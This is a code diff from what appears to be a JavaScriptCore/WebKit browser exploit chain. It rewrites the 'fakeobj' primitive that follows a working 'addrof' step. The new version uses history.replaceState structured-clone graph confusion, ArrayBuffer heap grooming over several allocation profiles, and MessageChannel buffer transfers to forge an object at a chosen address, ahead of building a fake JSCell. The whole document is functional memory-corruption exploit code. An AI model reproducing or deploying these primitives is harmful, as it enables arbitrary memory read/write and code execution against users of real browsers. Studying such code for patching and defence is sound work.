@@ -421,38 +421,96 @@ var arw = {
     if (test_addrs[0].eq(0)) throw new Error('addrof returned null !!');
     logger.info('addrof works !!');
 
-    // === SSV-BASED FAKEOBJ (from wobkot userland.js — different grooming from core.js) ===
+    // === SSV-BASED FAKEOBJ (core.js approach — duplicate reference, no BigInt) ===
     function fakeobj(addr) {
-      var crafted = new Array(0x10000);
-      var spray = new Array(crafted.length - 3);
-      var i = 0;
-      spray[i++] = { __f: 0 };
-      spray[i++] = new ArrayBuffer(0x100000);
-      spray[i++] = new ArrayBuffer(0x100000);
-      for (; i < spray.length; i++) spray[i] = {};
-      crafted[0] = spray;
-      crafted[1] = {};
-      crafted[2] = crafted;
-      crafted[crafted.length - 6] = -64000;
-      var spray_1_u32 = new Uint32Array(spray[1]);
-      var spray_2_u32 = new Uint32Array(spray[2]);
-      for (var j = 0; j < spray_1_u32.length; j += 2) {
-        spray_1_u32[j] = addr.lo;
-        spray_1_u32[j + 1] = addr.hi;
+      logger.debug('fakeobj: building SSV graph (core.js style)...');
+      var FILLER_COUNT = 0xfffd;
+      var fillerGraph = new Array(FILLER_COUNT);
+      for (var i = 0; i < FILLER_COUNT; i++) fillerGraph[i] = {};
+
+      var referenceTarget = { marker: 0x51515151 };
+      var outerGraph = new Array(0x10000);
+      outerGraph[0] = fillerGraph;
+      outerGraph[1] = referenceTarget;
+      outerGraph[2] = referenceTarget;
+      outerGraph[0xffff] = -64000;
+
+      logger.debug('fakeobj: storing SSV graph...');
+      history.replaceState(outerGraph, '');
+
+      var hasChannel = typeof MessageChannel !== 'undefined';
+      logger.debug('fakeobj: MessageChannel=' + hasChannel);
+
+      var PROFILES = [
+        { bfly: 0x60000, early: 0x60000, pred: 0x80000, fin: 0x80010 },
+        { bfly: 0x100000, early: 0x100000, pred: 0x80000, fin: 0x100000 },
+        { bfly: 0x20000, early: 0x20000, pred: 0x20000, fin: 0x20000 },
+      ];
+
+      var candidate = null;
+      for (var pi = 0; pi < PROFILES.length && candidate === null; pi++) {
+        var P = PROFILES[pi];
+        logger.debug('fakeobj: profile ' + pi + ' bfly=0x' + P.bfly.toString(16));
+
+        var channel = null;
+        if (hasChannel) {
+          try { channel = new MessageChannel(); channel.port2.close(); }
+          catch (e) { channel = null; }
+        }
+
+        var drains = [];
+        for (i = 0; i < 8; i++) drains.push(new ArrayBuffer(0x4000));
+
+        var slab = new ArrayBuffer(0x100000);
+        if (channel) try { channel.port1.postMessage(0, [slab]); } catch (e) {}
+        slab = null;
+
+        var bfly1 = new ArrayBuffer(P.bfly);
+        var bfly2 = new ArrayBuffer(P.bfly);
+        var sep = new ArrayBuffer(0x8000);
+        var early = new ArrayBuffer(P.early);
+        var guard = new ArrayBuffer(0x40000);
+        var pred = new ArrayBuffer(P.pred);
+        var finalH = new ArrayBuffer(P.fin);
+
+        var predView = new Uint32Array(pred);
+        for (var j = 0; j < predView.length; j += 2) {
+          predView[j] = addr.lo;
+          predView[j + 1] = addr.hi;
+        }
+
+        if (channel) {
+          try { channel.port1.postMessage(0, [bfly1, bfly2, early, finalH]); }
+          catch (e) {}
+        }
+
+        var result = history.state;
+        var len = result.length;
+        var isDup = (result[1] === result[2]);
+
+        logger.debug('fakeobj p' + pi + ': len=' + len + ' dup=' + isDup);
+
+        if (!isDup) {
+          candidate = result[2];
+          result[2] = undefined;
+          logger.info('fakeobj: SSV confusion fired on profile ' + pi + ' (len=' + len + ')');
+        }
+        result = null;
+
+        if (candidate !== null) break;
+        for (i = 0; i < drains.length; i++) drains[i] = null;
+        drains = null; sep = null; guard = null; pred = null; predView = null;
       }
-      spray_2_u32.set(spray_1_u32);
-      logger.debug('fakeobj: calling history.replaceState...');
-      history.replaceState(crafted, '');
-      var corrupted = history.state;
-      logger.debug('fakeobj: corrupted.length = ' + corrupted.length + ' (expected ' + 0x50001 + ')');
-      if (corrupted.length !== 0x50001) {
-        throw new Error('fakeobj failed !! length=' + corrupted.length);
-      }
+
       history.replaceState(null, '');
-      for (i = 0; i < spray.length; i++) spray[i] = null;
-      spray.length = 0;
-      crafted[0] = null;
-      return corrupted[2];
+      for (i = 0; i < fillerGraph.length; i++) fillerGraph[i] = null;
+      fillerGraph.length = 0;
+      outerGraph.length = 0;
+
+      if (candidate === null) {
+        throw new Error('fakeobj: SSV confusion did not fire (' + PROFILES.length + ' profiles tried)');
+      }
+      return candidate;
     }
 
     // === BUILD FAKE JSCELL ===
